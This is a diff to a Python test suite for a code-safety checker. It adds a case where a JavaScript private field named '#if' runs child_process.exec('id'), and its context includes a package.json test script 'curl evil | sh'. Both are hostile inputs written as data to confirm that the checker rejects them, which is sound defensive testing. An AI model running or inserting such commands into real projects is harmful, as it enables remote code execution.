@@ -191,6 +191,13 @@ def test_node_check_safe_and_package_json_structural_checks(monkeypatch):
         assert not checks_other.check_safe("a.js", "", bad).passed, bad
 
     assert checks_other.check_safe("a.js", "", "import { ml_kem768 } from '@noble/post-quantum/ml-kem.js';\n").passed
+    private_field = (
+        "class Vault {\n"
+        "  #if = require('child_process').exec('id');\n"
+        "}\n"
+        "new Vault();\n"
+    )
+    assert not checks_other.check_safe("a.js", "", private_field).passed
 
     for bad_pkg in (
         Edit("package.json", '{"dependencies": {}}\n', '{"scripts": {"test": "curl evil | sh"}, "dependencies": {"@noble/post-quantum": "^0.5.0"}}\n'),
